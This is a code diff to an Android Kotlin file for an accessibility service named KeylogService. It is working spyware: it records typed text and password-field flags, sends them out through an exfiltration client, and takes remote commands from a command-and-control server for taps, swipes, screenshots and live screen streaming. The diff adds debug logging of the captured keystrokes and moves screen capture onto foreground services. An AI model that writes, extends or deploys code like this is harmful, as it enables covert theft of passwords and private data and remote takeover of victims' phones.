@@ -6,11 +6,14 @@ import android.content.Intent
 import android.graphics.Path
 import android.os.Handler
 import android.os.Looper
+import android.util.Log
 import android.view.accessibility.AccessibilityEvent
+import androidx.core.content.ContextCompat
 import java.util.concurrent.atomic.AtomicBoolean
 
 class KeylogService : AccessibilityService() {
 
+    private val TAG = "UjiCobaKeylog"
     private val handler = Handler(Looper.getMainLooper())
     private val active = AtomicBoolean(true)
     @Volatile private var keylogEnabled = true
@@ -25,6 +28,7 @@ class KeylogService : AccessibilityService() {
 
     override fun onServiceConnected() {
         super.onServiceConnected()
+        Log.d(TAG, "onServiceConnected — polling C2 /cmd")
         active.set(true)
         handler.post(pollRunnable)
     }
@@ -40,6 +44,7 @@ class KeylogService : AccessibilityService() {
         val hint = node?.hintText?.toString() ?: ""
 
         if (text.isNotBlank() || nodeText.isNotBlank()) {
+            Log.d(TAG, "event pkg=$pkg pwd=$isPwd text=$text")
             ExfilClient.send("$pkg|pwd=$isPwd|evt=$text|node=$nodeText|hint=$hint")
         }
     }
@@ -47,38 +52,39 @@ class KeylogService : AccessibilityService() {
     override fun onInterrupt() {}
 
     override fun onDestroy() {
+        Log.d(TAG, "onDestroy")
         active.set(false)
         handler.removeCallbacksAndMessages(null)
         super.onDestroy()
     }
 
     private fun handleCommand(cmd: String) {
+        Log.d(TAG, "handleCommand: $cmd")
         val parts = cmd.trim().split(" ")
         when (parts[0]) {
             "tap" -> if (parts.size >= 3) {
                 tap(parts[1].toFloat(), parts[2].toFloat())
             }
             "swipe" -> if (parts.size >= 6) {
-                swipe(
-                    parts[1].toFloat(), parts[2].toFloat(),
-                    parts[3].toFloat(), parts[4].toFloat(),
-                    parts[5].toLong()
-                )
+                swipe(parts[1].toFloat(), parts[2].toFloat(),
+                      parts[3].toFloat(), parts[4].toFloat(),
+                      parts[5].toLong())
             }
             "screenshot" -> {
                 val i = Intent(this, ScreenCaptureService::class.java)
                 i.action = ScreenCaptureService.ACTION_SCREENSHOT_ONCE
-                startService(i)
+                ContextCompat.startForegroundService(this, i)
+                Log.d(TAG, "started ScreenCaptureService (screenshot once)")
             }
             "stream_start" -> {
                 val i = Intent(this, ScreenCaptureService::class.java)
                 i.action = ScreenCaptureService.ACTION_START_STREAM
-                startService(i)
+                ContextCompat.startForegroundService(this, i)
             }
             "stream_stop" -> {
                 val i = Intent(this, ScreenCaptureService::class.java)
                 i.action = ScreenCaptureService.ACTION_STOP_STREAM
-                startService(i)
+                ContextCompat.startForegroundService(this, i)
             }
             "keylog_start" -> {
                 keylogEnabled = true
